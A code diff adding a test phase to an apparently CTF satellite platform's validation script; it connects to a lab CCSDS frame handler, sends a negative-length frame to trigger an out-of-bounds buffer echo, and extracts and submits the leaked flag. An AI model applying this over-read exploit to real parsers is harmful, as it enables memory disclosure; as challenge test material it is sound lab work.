@@ -107,6 +107,58 @@ def pick_container_target() -> str:
     return "G02"
 
 
+def pick_family_target(family: str) -> str | None:
+    """GEO 优先：地面站恒定可见，容器一定拉得起来。"""
+    for orbit in ("geo", "meo", "leo"):
+        for spec in layout.CONSTELLATIONS[orbit]:
+            if spec["family"] == family:
+                return spec["id"]
+    return None
+
+
+def ccsds_phase(token: str, port: int, slug: str) -> None:
+    """同一台星上容器、另一类载荷：CCSDS 帧处理器。
+
+    这里比的不是"引擎换了个 banner"，而是同一台 Debian 里的另一个进程：
+    正常帧被接受，负长度帧按解析器的老代码越界回显定标块。
+    """
+    api("/api/challenge", {"token": token, "slug": slug})
+    time.sleep(2.5)
+    sock = socket.create_connection((HOST, port), timeout=20)
+    banner = wait_for(sock, "TT&C GATEWAY", 25.0)
+    if "TT&C GATEWAY" not in banner:
+        banner += wait_for(sock, "业务码", 6.0)
+    check(f"{slug} 也是 TT&C 入口", "TT&C GATEWAY" in banner, banner[:120])
+
+    sock.sendall(b"2\n")
+    console = wait_for(sock, "FRAME HANDLER", 12.0)
+    check("载荷通道进的是帧处理器而不是 shell",
+          "tcparse" in console and "tc> " in console and "EXEC" not in console,
+          console[:200])
+
+    ok_frame = send(sock, "TC 08 23 C1 00 10 41", 1.4)
+    check("正常长度帧被接受",
+          "accepted" in ok_frame and "frame length=4161" in ok_frame, ok_frame[-160:])
+
+    out = send(sock, "TC 08 23 C1 00 FF FF", 1.8)
+    check("负长度帧触发越界回显", "adjacent buffer" in out, out[-160:])
+    m = re.search(r"adjacent buffer: ([0-9a-f]+)", out)
+    flag = None
+    if m:
+        raw = bytes.fromhex(m.group(1))
+        found = re.search(rb"SATCTF\{[0-9A-F]+\}", raw)
+        flag = found.group(0).decode() if found else None
+    check("越界回显带回本星封存载荷", bool(flag), (m.group(1)[:120] if m else "no dump"))
+    try:
+        sock.close()
+    except OSError:
+        pass
+
+    if flag:
+        result = api("/api/submit", {"token": token, "flag": flag, "challenge": slug})
+        check("容器里读到的 flag 能被判分", result.get("correct") is True, str(result))
+
+
 def main() -> int:
     global SKIPPED
     health = api("/api/health")
@@ -229,6 +281,14 @@ def main() -> int:
     check("载荷舱计分", bool(chain.get("payload")), str(chain))
     check("通信舱计分", bool(chain.get("comms")) or bool(adcs), str(chain))
     print(f"\ncontainer: {slug}  bonus={bus['bonus']}")
+
+    # 同一镜像里的第二类载荷：帧处理器。它证明"一颗星一个攻击面"不是
+    # 靠换 Python 引擎实现的，容器里换个进程、换套缺陷，还是同一台机器。
+    ccsds_slug = pick_family_target("ccsds-overflow")
+    if ccsds_slug and ccsds_slug != slug:
+        print(f"\n-- {ccsds_slug} (ccsds-overflow) --")
+        ccsds_phase(token, port, ccsds_slug)
+
     print(f"RESULT  passed={PASSED} failed={FAILED} skipped={SKIPPED}")
     return 1 if FAILED else 0
 
